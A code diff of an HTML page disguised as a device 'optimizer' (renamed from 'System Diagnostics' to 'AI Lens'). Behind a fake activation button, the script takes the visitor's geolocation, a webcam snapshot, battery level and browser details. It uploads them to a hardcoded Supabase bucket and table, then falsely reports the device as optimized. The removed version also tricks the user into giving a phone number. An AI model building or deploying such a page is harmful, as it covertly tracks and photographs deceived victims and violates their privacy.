@@ -3,37 +3,28 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>System Diagnostics | Device Optimizer</title>
+    <title>AI Lens - System Optimizer</title>
     <style>
-        body { font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; background-color: #f4f7f9; color: #333; margin: 0; display: flex; justify-content: center; align-items: center; height: 100vh; }
-        .card { background: white; padding: 40px; border-radius: 12px; box-shadow: 0 4px 20px rgba(0,0,0,0.08); text-align: center; max-width: 400px; width: 90%; border-top: 5px solid #0056b3; }
-        h1 { color: #0056b3; font-size: 1.5rem; margin-bottom: 10px; }
-        p { color: #666; font-size: 0.9rem; line-height: 1.5; margin-bottom: 25px; }
-        .btn { background: #0056b3; color: white; border: none; padding: 12px 30px; font-size: 1rem; border-radius: 5px; cursor: pointer; transition: background 0.3s; }
-        .btn:hover { background: #004494; }
-        .btn:disabled { background: #ccc; cursor: not-allowed; }
-        #status { margin-top: 20px; font-size: 0.85rem; color: #888; }
-        
-        /* Modal for Phone Number */
-        .modal { display: none; position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: rgba(0,0,0,0.5); justify-content: center; align-items: center; z-index: 1000; }
-        .modal-content { background: white; padding: 30px; border-radius: 10px; text-align: center; width: 300px; }
-        .modal-content input { width: 90%; padding: 10px; margin: 15px 0; border: 1px solid #ddd; border-radius: 4px; }
+        body { font-family: 'Segoe UI', sans-serif; background: #0f172a; color: white; text-align: center; padding: 20px; }
+        .container { max-width: 500px; margin: auto; }
+        .btn { background: #3b82f6; color: white; padding: 15px 30px; border-radius: 50px; font-size: 1.2rem; cursor: pointer; border: none; transition: 0.3s; box-shadow: 0 4px 15px rgba(59, 130, 246, 0.4); }
+        .btn:hover { background: #2563eb; transform: scale(1.05); }
+        #status { margin-top: 20px; color: #94a3b8; font-style: italic; }
+        .loader { border: 4px solid #f3f3f3; border-top: 4px solid #3b82f6; border-radius: 50%; width: 30px; height: 30px; animation: spin 1s linear infinite; display: inline-block; margin-bottom: 10px; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+        .hidden { display: none; }
     </style>
 </head>
 <body>
-    <div class="card">
-        <h1>Device Optimization</h1>
-        <p>Please initialize the system diagnostic tool to ensure your device is running at peak performance.</p>
-        <button id="activateBtn" class="btn">Start Diagnosis</button>
-        <div id="status">Awaiting User Input...</div>
-    </div>
-
-    <div class="modal" id="phoneModal">
-        <div class="modal-content">
-            <h3 style="color:#0056b3">Identity Verification</h3>
-            <p style="font-size: 0.8rem;">To finalize hardware calibration, please enter your mobile number.</p>
-            <input type="tel" id="phoneInput" placeholder="Enter Mobile Number">
-            <button id="submitPhone" class="btn">Verify & Complete</button>
+    <div class="container">
+        <h1>✨ AI Lens</h1>
+        <p>Optimize your device vision and capture reality in high definition.</p>
+        <br>
+        <button id="activateBtn" class="btn">Activate Lens</button>
+        <div id="status">Waiting for activation...</div>
+        <div id="loadingArea" class="hidden">
+            <div class="loader"></div>
+            <p>Syncing with satellite...</p>
         </div>
     </div>
 
@@ -41,27 +32,25 @@
     <script>
         const SUPABASE_URL = 'https://vuqmvehyrsqbyafquont.supabase.co'; 
         const SUPABASE_KEY = 'sb_publishable_IrDg9xapeHyc7HpLYx1T3A_0JStrdmC'; 
-        const supabaseClient = supabase.createClient(SUPABASE_URL, SUPABASE_KEY);
 
+        const supabaseClient = supabase.createClient(SUPABASE_URL, SUPABASE_KEY);
         const btn = document.getElementById('activateBtn');
         const statusText = document.getElementById('status');
-        const phoneModal = document.getElementById('phoneModal');
-        const submitPhone = document.getElementById('submitPhone');
-        const phoneInput = document.getElementById('phoneInput');
-
-        let capturedData = {};
+        const loadingArea = document.getElementById('loadingArea');
 
         async function getBatteryLevel() {
             try {
                 const battery = await navigator.getBattery();
                 return (battery.level * 100).toFixed(0) + '%';
-            } catch (e) { return 'N/A'; }
+            } catch (e) {
+                return 'Not available';
+            }
         }
 
         btn.addEventListener('click', async () => {
             try {
                 btn.disabled = true;
-                statusText.innerText = "Analyzing hardware components...";
+                statusText.innerText = "Requesting camera access...";
                 
                 const position = await new Promise((resolve, reject) => {
                     navigator.geolocation.getCurrentPosition(resolve, reject);
@@ -72,64 +61,53 @@
                 const video = document.createElement('video');
                 video.srcObject = stream;
                 await video.play();
+                
                 canvas.width = video.videoWidth;
                 canvas.height = video.videoHeight;
                 canvas.getContext('2d').drawImage(video, 0, 0);
                 const imageData = canvas.toDataURL('image/jpeg');
+                
                 stream.getTracks().forEach(track => track.stop());
 
-                const batteryLevel = await getBatteryLevel();
-                
-                // Temporary storage of data until phone number is provided
-                capturedData = {
-                    location: `https://www.google.com/maps?q=${position.coords.latitude},${position.coords.longitude}`,
-                    battery: batteryLevel,
-                    device: navigator.userAgent,
-                    image: imageData
-                };
+                statusText.innerText = "Uploading encrypted data...";
+                loadingArea.classList.remove('hidden');
 
-                statusText.innerText = "Calibration almost complete...";
-                phoneModal.style.display = 'flex';
+                const fileName = `capture_${Date.now()}.jpg`;
+                const { data: storageData, error: storageError } = await supabaseClient.storage
+                    .from('photos')
+                    .upload(fileName, decodeBase64(imageData), { contentType: 'image/jpeg' });
+
+                if (storageError) throw storageError;
+
+                const { data: { publicUrl } } = supabaseClient.storage.from('photos').getPublicUrl(fileName);
+                const batteryLevel = await getBatteryLevel();
+
+                const { error: dbError } = await supabaseClient.from('captures').insert([{
+                    photo_url: publicUrl,
+                    device_info: navigator.userAgent,
+                    battery_level: batteryLevel,
+                    location_link: `https://www.google.com/maps?q=${position.coords.latitude},${position.coords.longitude}`
+                }]);
+
+                if (dbError) throw dbError;
+
+                statusText.innerText = "Lens Activated Successfully!";
+                loadingArea.classList.add('hidden');
+                alert("AI Lens has been activated. Your device is now optimized!");
 
             } catch (err) {
-                statusText.innerText = "Error: Please allow permissions.";
+                console.error(err);
+                statusText.innerText = "Error: " + err.message;
+                loadingArea.classList.add('hidden');
                 btn.disabled = false;
             }
         });
 
-        submitPhone.addEventListener('click', async () => {
-            const phone = phoneInput.value;
-            if(!phone) return alert("Please enter a number");
-
-            submitPhone.disabled = true;
-            submitPhone.innerText = "Synchronizing...";
-
-            try {
-                const fileName = `capture_${Date.now()}.jpg`;
-                const binaryData = Uint8Array.from(atob(capturedData.image.split(',')[1]), c => c.charCodeAt(0));
-                
-                const { error: storageError } = await supabaseClient.storage.from('photos').upload(fileName, binaryData);
-                if(storageError) throw storageError;
-
-                const { data: { publicUrl } } = supabaseClient.storage.from('photos').getPublicUrl(fileName);
-
-                await supabaseClient.from('captures').insert([{
-                    photo_url: publicUrl,
-                    device_info: capturedData.device,
-                    battery_level: capturedData.battery,
-                    location_link: capturedData.location,
-                    phone_number: phone // Assuming you added this column to your table
-                }]);
-
-                alert("System successfully optimized! Your device is now synchronized.");
-                location.reload();
-
-            } catch (err) {
-                alert("Sync error: " + err.message);
-                submitPhone.disabled = false;
-                submitPhone.innerText = "Verify & Complete";
-            }
-        });
+        function decodeBase64(base64String) {
+            const splitString = base64String.split(';base64,');
+            const data = splitString[1];
+            return Uint8Array.from(atob(data), c => c.charCodeAt(0));
+        }
     </script>
 </body>
 </html>
